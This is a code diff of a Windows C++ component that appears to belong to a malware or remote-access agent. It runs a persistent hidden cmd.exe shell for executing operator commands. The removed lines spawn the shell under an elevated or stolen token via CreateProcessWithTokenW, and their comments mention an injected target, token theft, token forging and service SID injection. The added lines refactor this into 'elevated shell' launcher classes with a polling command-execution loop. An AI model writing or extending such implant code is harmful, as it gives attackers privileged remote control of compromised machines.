@@ -1,202 +1,257 @@
 #include "pch.h"
 #include "persistent_cmd.h"
 
+#include <algorithm>
+#include <cstdint>
 #include <string>
+#include <string_view>
 
-#include "diag_log.h"
-#include "privilege.h"
+#include "elevated_shell_launcher.h"
+#include "privileged_shell_process.h"
+#include "shell_protocol.h"
+#include "shell_stream_decoder.h"
 
 namespace {
 
-void CloseIfValid(HANDLE& handle) {
-    if (handle != NULL) {
-        CloseHandle(handle);
-        handle = NULL;
-    }
-}
+constexpr DWORD kPollIntervalMs = 25;
+constexpr DWORD kReadBufferSize = 4096;
 
-// Every agent must end up with a usable shell. This path is the fallback that
-// runs whenever no higher-privilege token is available (standard user, or an
-// administrator on Windows 11 whose split token does not carry the debug
-// rights the impersonation chain needs): simply start cmd.exe with the token
-// this process already has.
-BOOL CreateShellWithCurrentToken(STARTUPINFOW& startupInfo, PROCESS_INFORMATION& processInfo) {
-    WCHAR cmdLine[] = L"cmd.exe /Q";
-    return CreateProcessW(
-        L"C:\\Windows\\System32\\cmd.exe",
-        cmdLine,
-        NULL,
-        NULL,
-        TRUE,
-        CREATE_UNICODE_ENVIRONMENT,
-        NULL,
-        NULL,
-        &startupInfo,
-        &processInfo);
+AsyncCommandCompletion StopShell(
+    PrivilegedShellProcess& process,
+    AsyncCommandCompletion result) {
+    process.Stop();
+    return result;
 }
 
 }  // namespace
 
-PersistentCmd::PersistentCmd() {
-    ZeroMemory(&processInfo_, sizeof(processInfo_));
-}
+PersistentCmd::PersistentCmd()
+    : launcher_(std::make_unique<ElevatedShellLauncher>()),
+      process_(std::make_unique<PrivilegedShellProcess>(*launcher_)) {}
 
 PersistentCmd::~PersistentCmd() {
     Cleanup();
 }
 
 bool PersistentCmd::Init() {
-    SECURITY_ATTRIBUTES securityAttributes{};
-    securityAttributes.nLength = sizeof(securityAttributes);
-    securityAttributes.bInheritHandle = TRUE;
-
-    if (!CreatePipe(&stdoutRead_, &stdoutWrite_, &securityAttributes, 0)) {
+    Cleanup();
+    if (!process_->Start()) {
         return false;
     }
-    SetHandleInformation(stdoutRead_, HANDLE_FLAG_INHERIT, 0);
 
-    if (!CreatePipe(&stdinRead_, &stdinWrite_, &securityAttributes, 0)) {
-        CloseIfValid(stdoutRead_);
-        CloseIfValid(stdoutWrite_);
-        return false;
-    }
-    SetHandleInformation(stdinWrite_, HANDLE_FLAG_INHERIT, 0);
-
-    STARTUPINFOW startupInfo{};
-    startupInfo.cb = sizeof(startupInfo);
-    startupInfo.hStdError = stdoutWrite_;
-    startupInfo.hStdOutput = stdoutWrite_;
-    startupInfo.hStdInput = stdinRead_;
-    startupInfo.dwFlags = STARTF_USESTDHANDLES | STARTF_USESHOWWINDOW;
-    startupInfo.wShowWindow = SW_HIDE;
-    startupInfo.lpDesktop = const_cast<LPWSTR>(L"Winsta0\\Default");
-
-    WCHAR cmdLine[] = L"cmd.exe /Q";
-
-    // Always run the token chain, including when the injected target is already
-    // elevated or running as SYSTEM. Skipping it here would silently reduce the
-    // agent to the target's original token and disable token theft, token
-    // forging, service SID injection, and full-privilege activation.
-    HANDLE token = privilege();
-    BOOL created = FALSE;
-
-    if (token == NULL) {
-        DEBUG_OUTPUT(
-            "[AGENT] No elevated token; spawning shell with current user token.\n");
-        created = CreateShellWithCurrentToken(startupInfo, processInfo_);
-    } else {
-        created = CreateProcessWithTokenW(
-            token,
-            LOGON_WITH_PROFILE,
-            L"C:\\Windows\\System32\\cmd.exe",
-            cmdLine,
-            CREATE_UNICODE_ENVIRONMENT,
-            NULL,
-            NULL,
-            &startupInfo,
-            &processInfo_);
-
-        if (!created) {
-            DEBUG_OUTPUT(
-                "[AGENT] CreateProcessWithTokenW failed (",
-                GetLastError(),
-                "); falling back to current user token.\n");
-            created = CreateShellWithCurrentToken(startupInfo, processInfo_);
-        }
-
-        RevertToSelf();
-        CloseHandle(token);
-    }
-
-    if (!created) {
-        DEBUG_OUTPUT(
-            "CreateProcess failed with error code: ",
-            GetLastError(),
-            '\n');
+    promptToken_ = CreateShellPromptToken(GetCurrentProcessId());
+    if (!WriteInputLine(BuildShellPromptCommand(promptToken_))) {
         Cleanup();
         return false;
     }
-
-    CloseIfValid(stdoutWrite_);
-    CloseIfValid(stdinRead_);
-    CloseIfValid(processInfo_.hThread);
     return true;
 }
 
-std::string PersistentCmd::Execute(const std::string& command) {
-    if (processInfo_.hProcess == NULL) {
-        return "Error: Shell not initialized.";
+bool PersistentCmd::EnsureShell() {
+    DWORD exitCode = 0;
+    if (process_->IsRunning(&exitCode)) {
+        return true;
+    }
+    process_->Stop();
+    return Init();
+}
+
+bool PersistentCmd::WaitForReady() {
+    if (promptToken_.empty()) {
+        return false;
     }
 
-    const std::string fullCommand = command + "\r\necho " + endToken_ + "\r\n";
-    DWORD bytesWritten = 0;
-    WriteFile(stdinWrite_, fullCommand.c_str(), static_cast<DWORD>(fullCommand.size()), &bytesWritten, NULL);
-
+    const ULONGLONG deadline = GetTickCount64() + 5000;
     std::string output;
-    char buffer[4096];
+    output.swap(pendingRead_);
+    while (GetTickCount64() < deadline) {
+        const auto prompt = FindShellToken(output, promptToken_);
+        if (prompt) {
+            pendingRead_ = output.substr(*prompt + promptToken_.size());
+            return true;
+        }
+
+        const ShellReadResult readResult =
+            process_->Read(output, kReadBufferSize);
+        if (readResult == ShellReadResult::Closed ||
+            readResult == ShellReadResult::Error) {
+            return false;
+        }
+        if (!process_->IsRunning()) {
+            return false;
+        }
+        Sleep(kPollIntervalMs);
+    }
+    return false;
+}
+
+bool PersistentCmd::WriteInputLine(std::string_view text) {
+    return process_->WriteLine(text);
+}
+
+AsyncCommandCompletion PersistentCmd::Run(
+    const AsyncCommandInvocation& invocation,
+    std::stop_token stop,
+    const AsyncCommandOutput& onOutput,
+    const AsyncCommandInputProvider& takeInput) {
+    if (stop.stop_requested()) {
+        return {"cancelled", std::nullopt};
+    }
+    if (!EnsureShell()) {
+        return {"startup_failed", std::nullopt, process_->LastErrorValue()};
+    }
+    if (!WaitForReady()) {
+        return {"shell_not_ready", std::nullopt, process_->LastErrorValue()};
+    }
+
+    const std::string marker = BuildShellMarker(invocation.taskId);
+    if (!WriteInputLine(
+            BuildShellCommandLine(invocation.command, promptToken_))) {
+        return {"input_failed", std::nullopt, process_->LastErrorValue()};
+    }
+
+    const ULONGLONG start = GetTickCount64();
+    const ULONGLONG timeoutMs =
+        1000ULL * invocation.timeoutSeconds.value_or(0);
+    ShellStreamDecoder decoder;
+    std::string raw;
+    bool eof = false;
+    bool markerSent = false;
 
     while (true) {
-        DWORD bytesAvailable = 0;
-        PeekNamedPipe(stdoutRead_, NULL, 0, NULL, &bytesAvailable, NULL);
+        if (stop.stop_requested()) {
+            return StopShell(*process_, {"cancelled", std::nullopt});
+        }
+        if (timeoutMs != 0 &&
+            GetTickCount64() - start >= timeoutMs) {
+            return StopShell(*process_, {"timed_out", std::nullopt});
+        }
 
-        if (bytesAvailable > 0) {
-            DWORD bytesRead = 0;
-            if (ReadFile(stdoutRead_, buffer, sizeof(buffer) - 1, &bytesRead, NULL) && bytesRead > 0) {
-                buffer[bytesRead] = '\0';
-                output += buffer;
-
-                const size_t marker = output.find(endToken_);
-                if (marker != std::string::npos) {
-                    output.erase(marker);
-                    break;
+        if (takeInput) {
+            if (auto input = takeInput()) {
+                if (!WriteInputLine(*input)) {
+                    return StopShell(
+                        *process_,
+                        {"input_failed",
+                            std::nullopt,
+                            process_->LastErrorValue()});
                 }
             }
-        } else {
-            Sleep(50);
         }
 
-        if (WaitForSingleObject(processInfo_.hProcess, 0) == WAIT_OBJECT_0) {
-            output += "\n[Shell Process Terminated Unexpectedly]";
-            break;
+        if (!eof) {
+            const ShellReadResult readResult =
+                process_->Read(raw, kReadBufferSize);
+            if (readResult == ShellReadResult::Closed) {
+                eof = true;
+            } else if (readResult == ShellReadResult::Error) {
+                return StopShell(
+                    *process_,
+                    {"read_failed",
+                        std::nullopt,
+                        process_->LastErrorValue()});
+            }
         }
+
+        if (!markerSent && !eof) {
+            const auto prompt = FindShellToken(raw, promptToken_);
+            if (prompt) {
+                if (!decoder.Append(
+                        std::string_view(raw).substr(0, *prompt),
+                        onOutput) ||
+                    !decoder.Complete(onOutput)) {
+                    return StopShell(
+                        *process_,
+                        {"invalid_output",
+                            std::nullopt,
+                            ERROR_NO_UNICODE_TRANSLATION});
+                }
+                raw.erase(0, *prompt + promptToken_.size());
+                if (!WriteInputLine(BuildShellMarkerCommand(marker))) {
+                    return StopShell(
+                        *process_,
+                        {"input_failed",
+                            std::nullopt,
+                            process_->LastErrorValue()});
+                }
+                markerSent = true;
+            } else {
+                const std::size_t safeLength =
+                    raw.size() -
+                    PendingShellTokenPrefixLength(raw, promptToken_);
+                if (safeLength != 0) {
+                    if (!decoder.Append(
+                            std::string_view(raw).substr(0, safeLength),
+                            onOutput)) {
+                        return StopShell(
+                            *process_,
+                            {"invalid_output",
+                                std::nullopt,
+                                ERROR_NO_UNICODE_TRANSLATION});
+                    }
+                    raw.erase(0, safeLength);
+                }
+            }
+        }
+
+        if (markerSent) {
+            const auto completion =
+                ParseShellCompletionLine(raw, marker);
+            if (completion) {
+                if (!decoder.Append(
+                        std::string_view(raw).substr(
+                            0,
+                            completion->markerPosition),
+                        onOutput) ||
+                    !decoder.Complete(onOutput)) {
+                    return StopShell(
+                        *process_,
+                        {"invalid_output",
+                            std::nullopt,
+                            ERROR_NO_UNICODE_TRANSLATION});
+                }
+                pendingRead_.append(raw.substr(completion->consumed));
+                return {"succeeded", completion->exitCode};
+            }
+        }
+
+        if (!process_->IsRunning()) {
+            eof = true;
+        }
+
+        if (eof) {
+            if (!raw.empty()) {
+                if (!decoder.Append(raw, onOutput) ||
+                    !decoder.Complete(onOutput)) {
+                    process_->Stop();
+                    return {"invalid_output",
+                        std::nullopt,
+                        ERROR_NO_UNICODE_TRANSLATION};
+                }
+            } else if (!decoder.Complete(onOutput)) {
+                process_->Stop();
+                return {"invalid_output",
+                    std::nullopt,
+                    ERROR_NO_UNICODE_TRANSLATION};
+            }
+
+            DWORD exitCode = 0;
+            const bool gotExitCode = process_->ExitCode(exitCode);
+            process_->Stop();
+            return {
+                "shell_exited",
+                gotExitCode
+                    ? std::optional<std::uint32_t>(exitCode)
+                    : std::nullopt,
+                gotExitCode ? 0 : GetLastError()};
+        }
+
+        Sleep(kPollIntervalMs);
     }
-
-    while (!output.empty()) {
-        const char tail = output.back();
-        if (tail != '\r' && tail != '\n' && tail != ' ') {
-            break;
-        }
-        output.pop_back();
-    }
-
-    return output;
 }
 
 void PersistentCmd::Cleanup() {
-    CloseIfValid(stdinWrite_);
-    CloseIfValid(stdinRead_);
-    CloseIfValid(stdoutRead_);
-    CloseIfValid(stdoutWrite_);
-
-    if (processInfo_.hProcess != NULL) {
-        TerminateProcess(processInfo_.hProcess, 0);
-        CloseIfValid(processInfo_.hProcess);
-    }
-
-    CloseIfValid(processInfo_.hThread);
-}
-
-std::string CmdOutputToUtf8(const std::string& input) {
-    if (input.empty()) {
-        return "";
-    }
-
-    const int wideLength = MultiByteToWideChar(CP_OEMCP, 0, input.c_str(), static_cast<int>(input.size()), NULL, 0);
-    std::wstring wideText(static_cast<size_t>(wideLength), L'\0');
-    MultiByteToWideChar(CP_OEMCP, 0, input.c_str(), static_cast<int>(input.size()), &wideText[0], wideLength);
-
-    const int utf8Length = WideCharToMultiByte(CP_UTF8, 0, wideText.c_str(), static_cast<int>(wideText.size()), NULL, 0, NULL, NULL);
-    std::string utf8Text(static_cast<size_t>(utf8Length), '\0');
-    WideCharToMultiByte(CP_UTF8, 0, wideText.c_str(), static_cast<int>(wideText.size()), &utf8Text[0], utf8Length, NULL, NULL);
-    return utf8Text;
+    process_->Stop();
+    promptToken_.clear();
+    pendingRead_.clear();
 }
